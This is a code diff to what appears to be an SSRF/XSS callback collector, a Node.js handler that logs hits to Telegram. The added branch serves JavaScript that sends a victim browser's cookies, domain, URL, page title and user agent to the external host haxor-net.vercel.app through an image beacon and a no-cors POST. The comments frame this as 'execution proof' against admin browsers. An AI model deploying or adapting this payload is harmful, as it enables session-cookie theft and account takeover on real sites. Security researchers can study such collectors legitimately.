@@ -76,8 +76,11 @@ module.exports = async function handler(req, res) {
   sendTelegram(tgLines.join("\n")).catch(() => {});
 
   // Optional: if ?fmt=html return HTML (some SSRF fetchers render previews)
-  const wantsHtml = (url.searchParams.get("fmt") || "").toLowerCase() === "html";
-  const wantsImage = (url.searchParams.get("fmt") || "").toLowerCase() === "img";
+  const fmt = (url.searchParams.get("fmt") || "").toLowerCase();
+  const wantsHtml = fmt === "html";
+  const wantsImage = fmt === "img";
+  // script-src / -js paths must return executable JS so admin-browser XSS proof fires
+  const wantsJs = fmt === "js" || marker.endsWith("-js") || marker.endsWith("/js");
 
   res.setHeader("Cache-Control", "no-store, no-cache, must-revalidate");
   res.setHeader("Access-Control-Allow-Origin", "*");
@@ -86,6 +89,23 @@ module.exports = async function handler(req, res) {
   if (wantsImage) {
     res.setHeader("Content-Type", "image/png");
     return res.status(200).send(PNG);
+  }
+
+  if (wantsJs) {
+    // Exfil browser context back to this same collector (second hit = execution proof)
+    const exfil = (hit.ts + "js").replace(/[^A-Za-z0-9._-]/g, "");
+    const target =
+      "https://haxor-net.vercel.app/ssrf/" +
+      encodeURIComponent(marker + "-exec") +
+      "?exfil=1";
+    const js =
+      "try{new Image().src=" + JSON.stringify(target) +
+      "+'&c='+encodeURIComponent(document.cookie)+'&d='+document.domain+'&u='+encodeURIComponent(location.href)+'&t='+encodeURIComponent(document.title)}catch(e){}" +
+      "try{fetch(" + JSON.stringify(target) +
+      ",{method:'POST',mode:'no-cors',body:JSON.stringify({cookie:document.cookie,domain:document.domain,href:location.href,title:document.title,ua:navigator.userAgent})})}catch(e){}";
+    res.setHeader("Content-Type", "application/javascript; charset=utf-8");
+    res.setHeader("X-Exfil-Tag", exfil);
+    return res.status(200).send(js);
   }
 
   if (wantsHtml) {
